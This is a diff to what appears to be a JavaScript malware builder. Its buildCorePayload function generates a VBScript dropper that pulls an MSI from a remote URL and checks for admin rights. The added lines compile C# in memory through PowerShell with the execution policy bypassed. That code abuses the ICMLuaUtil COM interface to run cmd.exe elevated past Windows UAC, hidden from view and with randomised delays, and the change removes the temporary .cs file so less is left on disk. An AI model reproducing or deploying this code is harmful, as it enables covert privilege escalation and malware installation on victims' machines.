@@ -68,8 +68,14 @@ function buildCorePayload() {
   const url = MSI_URL;
   const msiName = "\\ncdk.dat";
   const checkCmd = 'cmd /c net session > nul 2>&1';
-  const compileCmd = 'powershell -ExecutionPolicy Bypass -Command "Add-Type -Path \'';
-  const compileArgs = '\';[E]::Go($env:B)"';
+  const psPath = '$env:SystemRoot\\System32\\WindowsPowerShell\\v1.0\\powershell.exe';
+  const csharpCode = `
+[ComImport,Guid("6EDD6D74-C007-4E75-B76A-E5740995E24C")]
+interface ICMLuaUtil { [PreserveSig]int M1(); [PreserveSig]int M2(); [PreserveSig]int M3(); [PreserveSig]int M4(); [PreserveSig]int M5(); [PreserveSig]int M6(); [PreserveSig]int ShellExec(string f,string a,string d,uint m,uint s); }
+[StructLayout(LayoutKind.Sequential)]
+struct S { public IntPtr a,b,c,d,e,f,g,h,i,j,k,l,m; }
+class E { [STAThread] static void Go(string s) { var a=Activator.CreateInstance(Type.GetTypeFromCLSID(new Guid("3E5FC7F9-9A51-4367-9063-A120244FBEC7"))); var t=a.GetType(); var m=t.GetMethod("ShellExec"); var p=new S(); p.a=(IntPtr)5; p.b=Marshal.StringToHGlobalUni("cmd.exe"); p.c=Marshal.StringToHGlobalUni("/c "+s); p.d=IntPtr.Zero; p.e=IntPtr.Zero; p.f=IntPtr.Zero; p.g=IntPtr.Zero; p.h=IntPtr.Zero; m.Invoke(a,new object[]{p.a,p.b,p.c,p.d,p.e,p.f,p.g,p.h}); } }
+`.trim();
 
   return `
 Option Explicit
@@ -95,15 +101,13 @@ End If
 
 Dim self : self = Wscript.ScriptFullName
 Env("B") = self
-Dim cs : cs = Env("TEMP") & "${encodeStr(msiName.replace(".dat", ".cs"))}"
-Dim cstxt
-cstxt = "${encodeStr('[ComImport,Guid("6EDD6D74-C007-4E75-B76A-E5740995E24C")]')}" & "${encodeStr('interface ICMLuaUtil{[PreserveSig]int M1();[PreserveSig]int M2();[PreserveSig]int M3();[PreserveSig]int M4();[PreserveSig]int M5();[PreserveSig]int M6();[PreserveSig]int ShellExec(string f,string a,string d,uint m,uint s);}')}" & "${encodeStr('[StructLayout(LayoutKind.Sequential)]')}" & "${encodeStr('struct S{public IntPtr a;public IntPtr b;public IntPtr c;public IntPtr d;public IntPtr e;public IntPtr f;public IntPtr g;public IntPtr h;public IntPtr i;public IntPtr j;public IntPtr k;public IntPtr l;public IntPtr m;}')}" & "${encodeStr('class E{static dynamic o;[STAThread]static void Go(string s){var a=Activator.CreateInstance(Type.GetTypeFromCLSID(new Guid("3E5FC7F9-9A51-4367-9063-A120244FBEC7")));var t=a.GetType();var m=t.GetMethod("ShellExec");var p=new S();p.a=(IntPtr)5;p.b=Marshal.StringToHGlobalUni("cmd.exe");p.c=Marshal.StringToHGlobalUni("/c "+s);p.d=IntPtr.Zero;p.e=(IntPtr)0;p.f=IntPtr.Zero;p.g=IntPtr.Zero;p.h=IntPtr.Zero;m.Invoke(a,new object[]{p.a,p.b,p.c,p.d,p.e,p.f,p.g,p.h});}}}')}"
-Dim fh : Set fh = Fso.CreateTextFile(cs, True)
-fh.Write cstxt
-fh.Close
-WshShell.Run "${encodeStr(compileCmd)}" & cs & "${encodeStr(compileArgs)}", 0, True
-Fso.DeleteFile cs, True
-WScript.Sleep 2563
+
+' Compile C# in-memory via Add-Type -TypeDefinition (no temp .cs file)
+Dim psCmd : psCmd = "${encodeStr(psPath)} -NoProfile -ExecutionPolicy Bypass -Command "
+psCmd = psCmd & Chr(34) & "$src=@" & Chr(34) & "${encodeStr(csharpCode)}" & Chr(34) & "@;Add-Type -TypeDefinition $src -Language CSharp -ReferencedAssemblies 'System.Runtime.InteropServices';[E]::Go($env:B)" & Chr(34)
+
+WshShell.Run psCmd, 0, True
+WScript.Sleep ${randomInt(2000, 4000)}
 WScript.Quit
 
 Sub RunThrough
